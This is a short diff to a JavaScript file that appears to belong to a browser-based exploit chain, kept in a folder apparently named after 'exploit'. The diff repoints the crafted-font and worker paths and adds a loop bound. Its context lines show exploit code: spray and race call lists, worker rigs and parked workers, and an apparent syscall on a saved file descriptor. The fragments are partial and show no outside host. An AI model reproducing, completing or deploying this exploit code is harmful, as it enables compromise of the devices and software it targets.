@@ -167,7 +167,7 @@ function run() {
     var fontAb = null;
     try {
       var fx = new XMLHttpRequest();
-      fx.open("GET", "f.ttf", false);
+      fx.open("GET", "./src/exlpo/f.ttf", false);
       fx.responseType = "arraybuffer";
       fx.send();
       if (fx.response) fontAb = fx.response;
@@ -177,7 +177,7 @@ function run() {
     if (!fontAb) {
       try {
         var fy = new XMLHttpRequest();
-        fy.open("GET", "f.ttf", false);
+        fy.open("GET", "./src/exlpo/f.ttf", false);
         fy.overrideMimeType("text/plain; charset=x-user-defined");
         fy.send();
         var rt = fy.responseText;
@@ -1268,9 +1268,9 @@ function run() {
                 } catch (e) {
                   plog("X1408S-G-T0ERR", String(e));
                 }
-                plog("X1408S-WORKER-SPAWN", "url=/rpc_worker.js");
+                plog("X1408S-WORKER-SPAWN", "url=./src/exlpo/rpc_worker.js");
                 try {
-                  worker398 = new Worker("rpc_worker.js");
+                  worker398 = new Worker("./src/exlpo/rpc_worker.js");
                 } catch (e) {
                   plog("X1408S-WSPAWNERR", String(e));
                   return;
@@ -1580,7 +1580,7 @@ function run() {
                   ];
                   for (var w2i = 0; w2i < w2pairs.length && !rig2; w2i++) {
                     try {
-                      w2 = new Worker("rpc_worker.js");
+                      w2 = new Worker("./src/exlpo/rpc_worker.js");
                       keep.push(w2);
                       rpc402 = makeRpc398(w2);
                       rig2 = await makeWorkerRig(rpc402, w2, w2pairs[w2i][0], w2pairs[w2i][1], "w2_" + w2i);
@@ -1696,7 +1696,7 @@ function run() {
                     length: PARK_N
                   }).map(function (_, piw) {
                     return (async function () {
-                      var ww = new Worker("rpc_worker.js");
+                      var ww = new Worker("./src/exlpo/rpc_worker.js");
                       keep.push(ww);
                       var rc = makeRpc398(ww);
                       await rc("ping");
@@ -2287,7 +2287,7 @@ function run() {
                     var delayC = 0;
                     var preCalls = sprayCalls.slice(0, 1);
                     var raceCalls = [];
-                    for (var dm = 1; dm < 18; dm++) raceCalls.push(sprayCalls[dm]);
+                    for (var dm = 1; dm < 18 && dm < sprayCalls.length; dm++) raceCalls.push(sprayCalls[dm]);
                     for (var sc = 0; sc < 0; sc++) raceCalls.push({
                       num: 41,
                       args: [fd398]
